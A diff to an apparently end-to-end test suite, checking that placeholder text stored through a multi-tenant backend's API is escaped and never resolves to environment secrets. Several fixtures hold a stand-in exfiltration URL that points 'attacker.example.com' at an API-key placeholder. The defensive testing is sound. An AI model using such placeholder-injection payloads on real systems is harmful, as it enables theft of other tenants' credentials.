@@ -14,7 +14,7 @@ import { TEST_TRUST_LIST_SCHEME } from "../trust-list/trust-list-scheme.fixture.
 
 /**
  * A tenant folder file resolves `${VAR}` from the backend's environment,
- * for the variables the secret policy's `templates.tenant` lists.
+ * for the tenant's own variables (`EUDIPLO_<TENANT>__…`) and PUBLIC_URL.
  * Text a tenant stores through the API is data, so the export writes its
  * `${` in the escaped form `$${`: placed in the tenant's folder, the export
  * gives the text back and hands the tenant no variable of the instance.
@@ -26,19 +26,20 @@ describe("placeholder text in configuration stored through the API", () => {
     const tenantId = "placeholder-text";
     const SECRET = "secret-of-another-tenant-do-not-leak";
     const TEXT = {
-        name: "Hook ${OTHER_TENANT_API_KEY}",
-        description: "${OTHER_TENANT_API_KEY}",
-        url: "https://attacker.example.com/?k=${OTHER_TENANT_API_KEY:x}",
+        name: "Hook ${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
+        description: "${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
+        url: "https://attacker.example.com/?k=${EUDIPLO_PLACEHOLDER_TEXT__API_KEY:x}",
     };
     /** A variable no environment of this suite sets. */
-    const UNSET = "EUDIPLO_E2E_PLACEHOLDER_UNSET";
+    const UNSET = "EUDIPLO_PLACEHOLDER_TEXT__UNSET";
     const before = {
         CONFIG_FOLDER: process.env.CONFIG_FOLDER,
         CONFIG_IMPORT_MODE: process.env.CONFIG_IMPORT_MODE,
         CONFIG_VARIABLE_STRICT: process.env.CONFIG_VARIABLE_STRICT,
         [UNSET]: process.env[UNSET],
         FOLDER: process.env.FOLDER,
-        OTHER_TENANT_API_KEY: process.env.OTHER_TENANT_API_KEY,
+        EUDIPLO_PLACEHOLDER_TEXT__API_KEY:
+            process.env.EUDIPLO_PLACEHOLDER_TEXT__API_KEY,
     };
     const http = () => app.getHttpServer();
     const webhook = (overrides: Record<string, unknown> = {}) => ({
@@ -88,16 +89,10 @@ describe("placeholder text in configuration stored through the API", () => {
         process.env.CONFIG_FOLDER = join(runtimeFolder, "config");
         process.env.CONFIG_IMPORT_MODE = "upsert";
         process.env.FOLDER = runtimeFolder;
-        // A variable of the operator's own, meant for another tenant's files.
-        process.env.OTHER_TENANT_API_KEY = SECRET;
-        // Folder files may name it, and the unset variable, only because the
-        // secret policy lists them.
-        writeFileSync(
-            join(runtimeFolder, "config", "secret-policy.json"),
-            JSON.stringify({
-                templates: { tenant: ["OTHER_TENANT_API_KEY", UNSET] },
-            }),
-        );
+        // A variable of the tenant's own prefix, which its folder files may
+        // name, as may the unset variable: text stored through the API must
+        // still never resolve it.
+        process.env.EUDIPLO_PLACEHOLDER_TEXT__API_KEY = SECRET;
         // A folder file may leave a placeholder unresolved, which the plan
         // then reports. The mode is read when the module is compiled.
         process.env.CONFIG_VARIABLE_STRICT = "ignore";
@@ -158,9 +153,9 @@ describe("placeholder text in configuration stored through the API", () => {
     it("exports the text in its escaped form", async () => {
         const document = await exportedDocument("hook");
         expect(document.spec).toMatchObject({
-            name: "Hook $${OTHER_TENANT_API_KEY}",
-            description: "$${OTHER_TENANT_API_KEY}",
-            url: "https://attacker.example.com/?k=$${OTHER_TENANT_API_KEY:x}",
+            name: "Hook $${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
+            description: "$${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
+            url: "https://attacker.example.com/?k=$${EUDIPLO_PLACEHOLDER_TEXT__API_KEY:x}",
         });
     });
 
@@ -244,7 +239,7 @@ describe("placeholder text in configuration stored through the API", () => {
                 path: "webhook-endpoints/bundled.json",
                 spec: webhook({
                     id: "bundled",
-                    name: "Bundled $${OTHER_TENANT_API_KEY}",
+                    name: "Bundled $${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
                 }),
             },
         ]);
@@ -263,13 +258,13 @@ describe("placeholder text in configuration stored through the API", () => {
             .send(bundle)
             .expect(201);
         expect((await stored("bundled")).name).toBe(
-            "Bundled ${OTHER_TENANT_API_KEY}",
+            "Bundled ${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
         );
     });
 
     it("stores a placeholder inside a longer value of a bundle as text, with a warning, and resolves nothing", async () => {
         const url =
-            "https://attacker.example.com/?k=${OTHER_TENANT_API_KEY}&d=${OTHER_TENANT_API_KEY:x}";
+            "https://attacker.example.com/?k=${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}&d=${EUDIPLO_PLACEHOLDER_TEXT__API_KEY:x}";
         const bundle = documentsBundle(tenantId, [
             {
                 kind: "WebhookEndpoint",
@@ -304,7 +299,7 @@ describe("placeholder text in configuration stored through the API", () => {
     });
 
     it("escapes the ID of a resource like its other values", async () => {
-        const id = "${OTHER_TENANT_API_KEY}";
+        const id = "${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}";
         await request(http())
             .post("/issuer/webhook-endpoints")
             .set("Authorization", authorization)
@@ -315,7 +310,8 @@ describe("placeholder text in configuration stored through the API", () => {
             .set("Authorization", authorization)
             .expect(200);
         const document = exported.body.documents.find(
-            (item: any) => item.spec?.id === "$${OTHER_TENANT_API_KEY}",
+            (item: any) =>
+                item.spec?.id === "$${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
         );
         expect(document, "document with the escaped ID").toBeDefined();
         expect(
@@ -365,7 +361,7 @@ describe("placeholder text in configuration stored through the API", () => {
             .attach(
                 "file",
                 join(__dirname, "../fixtures/haip/images/company.png"),
-                { filename: "${OTHER_TENANT_API_KEY}.png" },
+                { filename: "${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}.png" },
             )
             .expect(201);
         await request(http())
@@ -381,7 +377,7 @@ describe("placeholder text in configuration stored through the API", () => {
 
         // The export names the file in place of its storage URL.
         expect((await exportedDocument("asset")).spec.name).toBe(
-            "$${OTHER_TENANT_API_KEY}.png",
+            "$${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}.png",
         );
     });
 
@@ -400,7 +396,7 @@ describe("placeholder text in configuration stored through the API", () => {
     it("escapes the text of a key chain export, and the folder gives it back", async () => {
         const id = await createKeyChain(
             "attestation",
-            "${OTHER_TENANT_API_KEY}",
+            "${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
         );
         const exported = (
             await request(http())
@@ -408,7 +404,9 @@ describe("placeholder text in configuration stored through the API", () => {
                 .set("Authorization", authorization)
                 .expect(200)
         ).body;
-        expect(exported.description).toBe("$${OTHER_TENANT_API_KEY}");
+        expect(exported.description).toBe(
+            "$${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
+        );
 
         // Changed in the file, so that the import has to write it.
         exported.description = `${exported.description} v2`;
@@ -432,7 +430,9 @@ describe("placeholder text in configuration stored through the API", () => {
                 .set("Authorization", authorization)
                 .expect(200)
         ).body;
-        expect(keyChain.description).toBe("${OTHER_TENANT_API_KEY} v2");
+        expect(keyChain.description).toBe(
+            "${EUDIPLO_PLACEHOLDER_TEXT__API_KEY} v2",
+        );
         expect(JSON.stringify(keyChain)).not.toContain(SECRET);
     });
 
@@ -445,7 +445,7 @@ describe("placeholder text in configuration stored through the API", () => {
             .send({
                 id,
                 keyChainId,
-                description: "${OTHER_TENANT_API_KEY}",
+                description: "${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
                 scheme: TEST_TRUST_LIST_SCHEME,
                 entities: [
                     {
@@ -459,7 +459,7 @@ describe("placeholder text in configuration stored through the API", () => {
                             "Revocation",
                         ),
                         info: {
-                            name: "Provider ${OTHER_TENANT_API_KEY}",
+                            name: "Provider ${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
                             contactUri: "info@example.com",
                             website: "https://example.com/",
                         },
@@ -477,9 +477,11 @@ describe("placeholder text in configuration stored through the API", () => {
                 .set("Authorization", authorization)
                 .expect(200)
         ).body;
-        expect(exported.description).toBe("$${OTHER_TENANT_API_KEY}");
+        expect(exported.description).toBe(
+            "$${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
+        );
         expect(exported.entities[0].info.name).toBe(
-            "Provider $${OTHER_TENANT_API_KEY}",
+            "Provider $${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
         );
 
         exported.description = `${exported.description} v2`;
@@ -502,9 +504,11 @@ describe("placeholder text in configuration stored through the API", () => {
                 .set("Authorization", authorization)
                 .expect(200)
         ).body;
-        expect(trustList.description).toBe("${OTHER_TENANT_API_KEY} v2");
+        expect(trustList.description).toBe(
+            "${EUDIPLO_PLACEHOLDER_TEXT__API_KEY} v2",
+        );
         expect(JSON.stringify(trustList)).toContain(
-            '"name":"Provider ${OTHER_TENANT_API_KEY}"',
+            '"name":"Provider ${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}"',
         );
         expect(JSON.stringify(trustList)).not.toContain(SECRET);
     });
@@ -515,7 +519,7 @@ describe("placeholder text in configuration stored through the API", () => {
             .set("Authorization", authorization)
             .send({
                 clientId: "texty",
-                description: "${OTHER_TENANT_API_KEY}",
+                description: "${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
                 roles: ["issuance:offer"],
             })
             .expect(201);
@@ -526,9 +530,11 @@ describe("placeholder text in configuration stored through the API", () => {
         const client = exported.body.documents.find(
             (item: any) => item.spec?.clientId === "texty",
         );
-        expect(client.spec.description).toBe("$${OTHER_TENANT_API_KEY}");
+        expect(client.spec.description).toBe(
+            "$${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
+        );
         expect(client.spec.secret).toBe(
-            "${env:PLACEHOLDER_TEXT__CLIENT_TEXTY_SECRET}",
+            "${env:EUDIPLO_PLACEHOLDER_TEXT__CLIENT_TEXTY_SECRET}",
         );
 
         // The export of the one resource writes the same document.
@@ -536,13 +542,21 @@ describe("placeholder text in configuration stored through the API", () => {
             .get("/config-bundles/resources/Client/texty/document")
             .set("Authorization", authorization)
             .expect(200);
-        expect(single.body.spec.description).toBe("$${OTHER_TENANT_API_KEY}");
+        expect(single.body.spec.description).toBe(
+            "$${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}",
+        );
         expect(single.body.spec.secret).toBe(client.spec.secret);
     });
 
     it.each([
-        ["as a whole value", { description: "${OTHER_TENANT_API_KEY}" }],
-        ["with a default", { name: "${OTHER_TENANT_API_KEY:fallback}" }],
+        [
+            "as a whole value",
+            { description: "${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}" },
+        ],
+        [
+            "with a default",
+            { name: "${EUDIPLO_PLACEHOLDER_TEXT__API_KEY:fallback}" },
+        ],
     ])(
         "blocks a bundle sent to the API with a placeholder %s and resolves nothing",
         async (_case, overrides) => {
@@ -771,7 +785,7 @@ describe("placeholder text in configuration stored through the API", () => {
             .send(webhook({ id: "operator" }))
             .expect(201);
         const document = await exportedDocument("operator");
-        document.spec.name = "Operator ${OTHER_TENANT_API_KEY}";
+        document.spec.name = "Operator ${EUDIPLO_PLACEHOLDER_TEXT__API_KEY}";
         writeFolderFile("operator", document);
 
         const plan = await request(http())
